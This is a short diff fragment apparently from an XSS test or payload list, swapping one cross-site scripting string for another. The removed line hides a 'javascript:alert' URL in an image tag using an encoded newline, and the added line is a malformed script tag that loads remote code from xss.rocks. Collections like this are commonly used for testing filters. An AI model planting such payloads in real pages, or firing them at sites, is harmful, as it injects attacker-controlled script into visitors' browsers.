@@ -4,4 +4,4 @@
 
 <</p>
 </div><div>>
-<IMG SRC="jav&#x0A;ascript:alert('XSS');">
+<SCRIPT SRC=http://xss.rocks/xss.js?< B >
